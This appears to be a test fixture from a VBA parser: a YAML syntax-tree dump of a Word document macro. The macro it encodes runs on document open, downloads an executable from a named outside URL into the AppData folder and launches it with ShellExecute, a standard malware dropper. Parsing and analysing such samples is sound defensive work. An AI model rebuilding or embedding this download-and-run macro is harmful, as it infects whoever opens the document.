@@ -1,0 +1,585 @@
+case: 42c9491a576ec29dac88698fd62972d6f42fb7286bd9e62d12b2a86f3e8b7634
+modules:
+- path: scripts/word/vbaProject.bin/ThisDocument.cls
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"ThisDocument"'
+    - type: attribute
+      line: 2
+      name: VB_Base
+      value: '"1Normal.ThisDocument"'
+    - type: attribute
+      line: 3
+      name: VB_GlobalNameSpace
+      value: 'False'
+    - type: attribute
+      line: 4
+      name: VB_Creatable
+      value: 'False'
+    - type: attribute
+      line: 5
+      name: VB_PredeclaredId
+      value: 'True'
+    - type: attribute
+      line: 6
+      name: VB_Exposed
+      value: 'True'
+    - type: attribute
+      line: 7
+      name: VB_TemplateDerived
+      value: 'True'
+    - type: attribute
+      line: 8
+      name: VB_Customizable
+      value: 'True'
+    - type: statement
+      line: 9
+      kind:
+        type: declare
+        visibility: private
+        ptr_safe: false
+        kind: function
+        name: ShellExecute
+        lib: shell32.dll
+        alias: ShellExecuteA
+        parameters:
+        - name: hWnd
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        - name: lpOperation
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        - name: lpFile
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        - name: lpParameters
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        - name: lpDirectory
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        - name: nShowCmd
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        return_type: Long
+    - type: statement
+      line: 11
+      kind:
+        type: declare
+        visibility: private
+        ptr_safe: false
+        kind: function
+        name: URLDownloadToFile
+        lib: urlmon
+        alias: URLDownloadToFileA
+        parameters:
+        - name: pCaller
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        - name: szURL
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        - name: szFileName
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        - name: dwReserved
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        - name: lpfnCB
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        return_type: Long
+    - type: procedure
+      procedure:
+        line: 16
+        end_line: 20
+        name: Document_Open
+        kind: sub
+        visibility: private
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 18
+          kind:
+            type: call
+            callee:
+              source: ChangeNumbers
+              kind:
+                type: identifier
+                name: ChangeNumbers
+            args: []
+            explicit_call: false
+    - type: procedure
+      procedure:
+        line: 26
+        end_line: 39
+        name: ChangeNumbers
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 27
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: text
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+            - name: text1
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+            - name: text2
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 28
+          kind:
+            type: assignment
+            target:
+              source: text1
+              kind:
+                type: identifier
+                name: text1
+            value:
+              source: '"filetest.EXE"'
+              kind:
+                type: literal
+                literal: string
+                value: filetest.EXE
+            set: false
+            explicit_let: false
+        - line: 29
+          kind:
+            type: assignment
+            target:
+              source: text2
+              kind:
+                type: identifier
+                name: text2
+            value:
+              source: Environ$("AppData") & text1
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: Environ$("AppData")
+                  kind:
+                    type: call
+                    callee:
+                      source: Environ$
+                      kind:
+                        type: identifier
+                        name: Environ$
+                    args:
+                    - name: null
+                      value:
+                        source: '"AppData"'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: AppData
+                right:
+                  source: text1
+                  kind:
+                    type: identifier
+                    name: text1
+            set: false
+            explicit_let: false
+        - line: 31
+          kind:
+            type: assignment
+            target:
+              source: text
+              kind:
+                type: identifier
+                name: text
+            value:
+              source: '"http://www.ilaunchmanager.com/x/wp-content/plugins/fb-infiltrator-personal/dl.php"'
+              kind:
+                type: literal
+                literal: string
+                value: http://www.ilaunchmanager.com/x/wp-content/plugins/fb-infiltrator-personal/dl.php
+            set: false
+            explicit_let: false
+        - line: 33
+          kind:
+            type: call
+            callee:
+              source: ChangeText
+              kind:
+                type: identifier
+                name: ChangeText
+            args:
+            - source: text
+              kind:
+                type: identifier
+                name: text
+            - source: text2
+              kind:
+                type: identifier
+                name: text2
+            explicit_call: false
+        - line: 36
+          kind:
+            type: simple
+            kind: end
+        - line: 37
+          kind:
+            type: exit
+            target: Sub
+    - type: procedure
+      procedure:
+        line: 40
+        end_line: 55
+        name: ChangeText
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters:
+        - name: a
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: null
+          default: null
+        - name: b
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        return_type: null
+        body:
+        - line: 42
+          kind:
+            type: call
+            callee:
+              source: URLDownloadToFile
+              kind:
+                type: identifier
+                name: URLDownloadToFile
+            args:
+            - source: '0'
+              kind:
+                type: literal
+                literal: number
+                value: '0'
+            - source: a
+              kind:
+                type: identifier
+                name: a
+            - source: b
+              kind:
+                type: identifier
+                name: b
+            - source: '0'
+              kind:
+                type: literal
+                literal: number
+                value: '0'
+            - source: '0'
+              kind:
+                type: literal
+                literal: number
+                value: '0'
+            explicit_call: false
+        - line: 43
+          kind:
+            type: call
+            callee:
+              source: ShellExecute
+              kind:
+                type: identifier
+                name: ShellExecute
+            args:
+            - source: '0'
+              kind:
+                type: literal
+                literal: number
+                value: '0'
+            - source: '"open"'
+              kind:
+                type: literal
+                literal: string
+                value: open
+            - source: b
+              kind:
+                type: identifier
+                name: b
+            - source: '""'
+              kind:
+                type: literal
+                literal: string
+                value: ''
+            - source: vbNullString
+              kind:
+                type: identifier
+                name: vbNullString
+            - source: vbNormalFocus
+              kind:
+                type: identifier
+                name: vbNormalFocus
+            explicit_call: false
+        - line: 45
+          kind:
+            type: simple
+            kind: end
+        - line: 53
+          kind:
+            type: exit
+            target: Sub
+    diagnostics: []
+  expressions:
+  - line: 18
+    context: call.callee
+    expression:
+      source: ChangeNumbers
+      kind:
+        type: identifier
+        name: ChangeNumbers
+  - line: 28
+    context: assignment.target
+    expression:
+      source: text1
+      kind:
+        type: identifier
+        name: text1
+  - line: 28
+    context: assignment.value
+    expression:
+      source: '"filetest.EXE"'
+      kind:
+        type: literal
+        literal: string
+        value: filetest.EXE
+  - line: 29
+    context: assignment.target
+    expression:
+      source: text2
+      kind:
+        type: identifier
+        name: text2
+  - line: 29
+    context: assignment.value
+    expression:
+      source: Environ$("AppData") & text1
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: Environ$("AppData")
+          kind:
+            type: call
+            callee:
+              source: Environ$
+              kind:
+                type: identifier
+                name: Environ$
+            args:
+            - name: null
+              value:
+                source: '"AppData"'
+                kind:
+                  type: literal
+                  literal: string
+                  value: AppData
+        right:
+          source: text1
+          kind:
+            type: identifier
+            name: text1
+  - line: 31
+    context: assignment.target
+    expression:
+      source: text
+      kind:
+        type: identifier
+        name: text
+  - line: 31
+    context: assignment.value
+    expression:
+      source: '"http://www.ilaunchmanager.com/x/wp-content/plugins/fb-infiltrator-personal/dl.php"'
+      kind:
+        type: literal
+        literal: string
+        value: http://www.ilaunchmanager.com/x/wp-content/plugins/fb-infiltrator-personal/dl.php
+  - line: 33
+    context: call.callee
+    expression:
+      source: ChangeText
+      kind:
+        type: identifier
+        name: ChangeText
+  - line: 33
+    context: call.arg
+    expression:
+      source: text
+      kind:
+        type: identifier
+        name: text
+  - line: 33
+    context: call.arg
+    expression:
+      source: text2
+      kind:
+        type: identifier
+        name: text2
+  - line: 42
+    context: call.callee
+    expression:
+      source: URLDownloadToFile
+      kind:
+        type: identifier
+        name: URLDownloadToFile
+  - line: 42
+    context: call.arg
+    expression:
+      source: '0'
+      kind:
+        type: literal
+        literal: number
+        value: '0'
+  - line: 42
+    context: call.arg
+    expression:
+      source: a
+      kind:
+        type: identifier
+        name: a
+  - line: 42
+    context: call.arg
+    expression:
+      source: b
+      kind:
+        type: identifier
+        name: b
+  - line: 42
+    context: call.arg
+    expression:
+      source: '0'
+      kind:
+        type: literal
+        literal: number
+        value: '0'
+  - line: 42
+    context: call.arg
+    expression:
+      source: '0'
+      kind:
+        type: literal
+        literal: number
+        value: '0'
+  - line: 43
+    context: call.callee
+    expression:
+      source: ShellExecute
+      kind:
+        type: identifier
+        name: ShellExecute
+  - line: 43
+    context: call.arg
+    expression:
+      source: '0'
+      kind:
+        type: literal
+        literal: number
+        value: '0'
+  - line: 43
+    context: call.arg
+    expression:
+      source: '"open"'
+      kind:
+        type: literal
+        literal: string
+        value: open
+  - line: 43
+    context: call.arg
+    expression:
+      source: b
+      kind:
+        type: identifier
+        name: b
+  - line: 43
+    context: call.arg
+    expression:
+      source: '""'
+      kind:
+        type: literal
+        literal: string
+        value: ''
+  - line: 43
+    context: call.arg
+    expression:
+      source: vbNullString
+      kind:
+        type: identifier
+        name: vbNullString
+  - line: 43
+    context: call.arg
+    expression:
+      source: vbNormalFocus
+      kind:
+        type: identifier
+        name: vbNormalFocus
